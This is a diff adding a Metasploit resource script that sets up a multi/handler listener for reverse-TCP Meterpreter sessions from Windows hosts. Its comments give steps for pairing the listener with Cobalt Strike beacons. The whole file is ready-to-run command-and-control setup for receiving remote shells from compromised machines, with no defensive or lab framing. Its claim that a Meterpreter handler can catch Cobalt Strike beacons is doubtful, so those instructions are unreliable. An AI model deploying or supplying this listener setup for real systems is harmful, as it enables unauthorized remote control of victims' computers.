@@ -1,0 +1,17 @@
+# Cobalt Strike Beacon Handler (MSF Multi/Handler for foreign beacons)
+# Note: Cobalt Strike uses its own teamserver. This is for catching beacons via MSF if needed.
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp   # Adjust to match your CS payload staging
+set LHOST YOUR_IP
+set LPORT 4444
+set ExitOnSession false
+# run -j
+
+# INSTRUCTIONS for Cobalt Strike:
+# 1. In Cobalt Strike, set up a listener (HTTP, HTTPS, DNS, SMB, etc.)
+# 2. Use 'windows/beacon_http/reverse_http' style in CS
+# 3. For MSF compatibility, generate stageless beacon and catch with matching payload
+# 4. Common CS protocols: HTTP, HTTPS, DNS, SMB
+# 5. Run this .rc in msfconsole to listen if using hybrid setup
+# 6. Replace YOUR_IP and adjust port to match your CS listener
